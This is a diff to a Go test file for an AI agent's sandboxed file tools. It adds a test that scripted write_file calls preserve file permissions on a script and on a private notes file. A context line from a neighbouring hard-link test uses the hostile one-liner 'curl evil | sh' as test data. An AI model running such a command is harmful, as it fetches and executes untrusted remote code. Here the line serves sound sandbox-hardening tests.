@@ -6,6 +6,7 @@ import (
 	"crypto/rand"
 	"errors"
 	"fmt"
+	"io/fs"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -308,6 +309,43 @@ func TestFilePaths_writeReplacesAHardLinkedName(t *testing.T) {
 
 	if got, _ := os.ReadFile(root + "/workspace/notes"); string(got) != "curl evil | sh" {
 		t.Errorf("the workspace file holds %q, want what was written", got)
+	}
+}
+
+// TestFilePaths_writeKeepsTheFileMode: a write replaces a file's text and
+// keeps its mode, as a write into the file would: a script stays
+// executable and a private file stays private.
+func TestFilePaths_writeKeepsTheFileMode(t *testing.T) {
+	root, guest := rootedGuest(t)
+	plant(t, root, map[string]string{"/workspace/run.sh": "echo old\n", "/home/ubuntu/notes.txt": "old"})
+
+	modes := map[string]fs.FileMode{"/workspace/run.sh": 0o755, "/home/ubuntu/notes.txt": 0o600}
+	for at, mode := range modes {
+		if err := os.Chmod(root+at, mode); err != nil {
+			t.Fatal(err)
+		}
+	}
+
+	synctest.Test(t, func(t *testing.T) {
+		b := newBots(t, guest, 0)
+		b.model.Script(model.Calls(
+			model.Call("call-script", "write_file", map[string]string{"path": "/workspace/run.sh", "content": "echo new\n"}),
+			model.Call("call-notes", "write_file", map[string]string{"path": "/home/ubuntu/notes.txt", "content": "new"}),
+		), model.Text("Done."))
+
+		b.post("Update my files")
+		synctest.Wait()
+	})
+
+	for at, mode := range modes {
+		info, err := os.Stat(root + at)
+		if err != nil || info.Mode().Perm() != mode {
+			t.Errorf("%s after the write: %v, %v; want mode %v", at, info.Mode(), err, mode)
+		}
+	}
+
+	if got, _ := os.ReadFile(root + "/workspace/run.sh"); string(got) != "echo new\n" {
+		t.Errorf("run.sh holds %q, want what was written", got)
 	}
 }
 
